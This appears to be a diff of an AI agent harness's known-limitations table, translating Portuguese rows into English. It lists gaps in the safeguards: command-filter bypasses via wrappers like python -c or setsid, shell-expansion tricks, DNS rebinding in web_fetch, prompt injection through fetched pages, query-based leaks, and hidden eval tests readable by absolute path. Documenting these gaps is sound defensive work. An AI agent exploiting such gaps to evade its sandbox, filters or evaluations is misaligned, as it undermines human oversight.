-| Q59 | `max_iterations = 12` do revisor não basta para a mudança da F3d-3 (`completed_unreviewed`); aprovação falsa não ocorreu, mas revisão inconclusiva também não prova nada |
-| Q59 | `reference/` e os testes ocultos ficam em `evals/`, fora da sala; com `backend = "local"` (sem jail) o agente poderia lê-los por caminho absoluto |
-| Q59 | Os demais `Bun.spawn` do `src/` sem `env` explícito também não veem mutação do `process.env`; só o do `hxAgent` dependia disso (A70) |
-| Q60 | Detecção pelo texto do erro: se o provedor mudar a mensagem, a cota esgotada volta a ser repedida a cada chamada (sem quebrar nada, só mais lento). Uma conta re-autenticada no proxy só volta a ser usada quando os 15 min expiram |
-| Q61 | O turno final do revisor decide sem poder abrir arquivo: pode reprovar por não ter visto (o prompt manda reprovar só o que contradiz). Os oráculos das F4/F5c/F6 aceitam leituras que a tarefa deixa abertas (formato de `dia`, ordem, nível de cada alerta); uma solução que acerte essas escolhas de outro jeito passa |
-| Q62 | A medição da Q29 é aproximada: os eventos guardam 300 caracteres do resultado e o tamanho sai do crescimento do prompt (piso 3,1%, teto 72% se cada turno de várias ferramentas contar inteiro) |
+| R1 | A user edit **during** the run enters the final state and is reverted with the run; runs before the seal are not reversible; a revert without `--dry-run` applies directly |
+| R2/R7/S3 | Worktree isolation only on the local backend (ssh/container/jail refuse with an error); orphan worktree after SIGKILL until `git worktree prune`; on ext4 the `node_modules` copy is a real copy on disk; the macOS path was only tested through the argv |
+| R3 | The resumed phase starts from scratch (conversation lost, cost paid again, no effect dedupe); Q24.4/Q24.5 without a strong test |
+| R4 | `--path-format=absolute` requires git ≥ 2.31 |
+| S2 | Wrappers outside the list (`setsid`, `taskset`, `unshare`, `ssh host cmd`, `python -c`, `busybox sh`) still pass; an unknown option produces a false positive (`sudo --nova grep -r kill src` blocked); path comparison is case-sensitive; an ADR created by `hx wiki new adr` cannot be edited by `edit_file` |
+| S3 | The secrets filter also leaves `credentials`, `*.p12`, `.gnupg/` out of the snapshot, and the revert does not undo them; the slow-copy warning fires with the machine under load even with reflink |
+| S5 | `run_command` does not detect a re-edit of a file that was already dirty (the porcelain does not change) |
+| Tests | A flaky failure under load, not reproduced in isolation: case 07's `vite build` killed by SIGKILL in `test/eval/cases.test.ts` (three `it.concurrent` oracles); no OOM in the kernel log |
+| Jail | Domain network only covers SOCKS clients (e.g. `curl` via `ALL_PROXY`) through a unix socket: ai-jail denies TCP on loopback, so `bun install`/`npm`/`pip`/`git` over the network inside the jail are not supported; opaque TLS tunnel (no SNI inspection) |
+| Q50 | **DNS rebinding:** `web_fetch` checks the addresses and then `fetch` resolves the name again; a hostile DNS can swap the public IP for an internal one between the two resolutions (the manual redirect re-checks each hop, not the connection). Closing it requires connecting to the checked IP with the name's SNI/`Host` |
+| Q50 | **Content injection:** the fetched text enters the researcher's context; the defense is in the prompt (`<untrusted_web_content>`, profile and skill) and in scope (the researcher only reads, without `run_command` or writes), not in code. An injected instruction can still bias the report the parent receives |
+| Q50 | **Leak through a query:** the internet is open; whatever goes in the URL or the query leaves the machine. Mitigated by the prompt (no code/secret in a query), by redaction in the event and by `hx doctor`, which shows who has network; there is no outbound content filter |
+| Q50 | DuckDuckGo may rate-limit or change the HTML: `web_search` returns `ERROR` (no result), without an automatic alternative |
+| Q51 | **Legitimate silent run:** a single step without an event for more than `max_idle_seconds` — `claude -p` (the runner only emits start and end), a long worker or a gate (`runGates` does not emit per gate until it finishes) — is stopped as idle. Mitigation: the limit is 1 h and configurable (0 turns it off) |
+| Q51 | Gate and preflight do not receive the abort signal: the watchdog fires, but the run only closes when the step in progress returns |
+| Q52 | **Agentic run without a commit:** a manager that ends without any `commit` attempt keeps its own outcome (`completed` if it ended well); the outcome only reads what happened, not what was left untried |
+| Q52 | **Coverage by agent name:** a failed delegation is considered covered by any later successful delegation to the same agent, even for another part of the task; `report.json` does not know whether the scope was the same |
+| Q52 | The interactive session (`openSession`) keeps the children on the normal `[budget]`; only `hx run --agentic` switches to `[budget_agentic]` |
+| Q53 | The filter does not model `$'…'` nor brace expansion `{a,b}`: the text passes as an argument and bash expands it; the allowlist still checks each part's program, so this does not open a new program, but the real argv may differ from what the filter saw |
+| Q56 | The detached run has no owner: if nobody calls `hx_status`, a stuck run only stops at the inactivity limit (Q51) or at the total (3 h); `hx_runs` shows `stopped` when the process died without `run_end` |
+| Q56 | `hx_interrupt` only reaches runs on this machine (local pid); a run launched on another machine is not interrupted by MCP |
+| Q57 | **Salvage with someone else's dirt:** the diff from before IMPLEMENT is the base; an outside process that changes the working tree during the phase counts as the agent's work and goes to the gates (which decide) |
+| Q57 | The list of new files is the untracked ones at the end of the phase: an untracked file that already existed before the run appears as new to the reviewer and may produce `stray_file_suspect` |
+| Q57 | `stray_file_suspect` is by name: a scratch file with an ordinary name (an a2.test.ts) passes without warning; the real filter is the reviewer |
+| Q58 | Detection is by the provider's error text; if it changes the message, the 400 becomes fatal again (and the test does not notice). A model marked as without streaming stays that way until the process ends |
+| Q59 | Small suite at the ceiling: 3 cases, k=1, 3/3 in the first baseline; it may not separate a regression from noise. More cases or k=3 before using the comparator as a gate |
+| Q59 | The real reviewer was the fallback: with `gpt-5.6-terra` at 429, the M2 measurement holds for `claude-sonnet-5`. On every call hx requests the primary model again (A46's 15-min cooldown covered catalog 400s, not 429; resolved by Q60) |
+| Q59 | The reviewer's `max_iterations = 12` is not enough for the F3d-3 change (`completed_unreviewed`); no false approval occurred, but an inconclusive review proves nothing either |
+| Q59 | `reference/` and the hidden tests live in `evals/`, outside the room; with `backend = "local"` (without the jail) the agent could read them by absolute path |
+| Q59 | The other `Bun.spawn` calls in `src/` without an explicit `env` also do not see mutations of `process.env`; only `hxAgent`'s depended on it (A70) |
+| Q60 | Detection by the error text: if the provider changes the message, the exhausted quota goes back to being requested on every call (without breaking anything, just slower). An account re-authenticated in the proxy is only used again when the 15 min expire |
+| Q61 | The reviewer's final turn decides without being able to open a file: it may fail something for not having seen it (the prompt says to fail only what contradicts). The F4/F5c/F6 oracles accept readings the task leaves open (format of `dia`, order, level of each alert); a solution that makes those choices differently passes |
+| Q62 | Q29's measurement is approximate: the events keep 300 characters of the result and the size comes from the growth of the prompt (floor 3.1%, ceiling 72% if each multi-tool turn counts in full) |
